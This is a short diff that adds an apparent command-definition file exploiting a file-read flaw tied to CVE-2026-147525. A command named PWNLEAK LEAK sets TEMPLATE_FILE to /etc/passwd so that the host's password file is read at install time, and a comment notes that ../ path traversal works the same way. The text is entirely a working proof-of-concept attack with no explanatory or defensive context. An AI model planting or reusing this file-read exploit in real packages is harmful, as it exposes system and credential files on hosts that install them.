@@ -1,0 +1,5 @@
+# The TEMPLATE_FILE below is read off the host at install time (CVE-2026-147525).
+# Absolute path is used for a deterministic read; ../ traversal works the same way.
+COMMAND PWNLEAK LEAK BIG_ENDIAN "Reads a host file through TEMPLATE_FILE"
+  TEMPLATE_FILE /etc/passwd
+  APPEND_PARAMETER DATA 8 UINT 0 255 0 "placeholder"
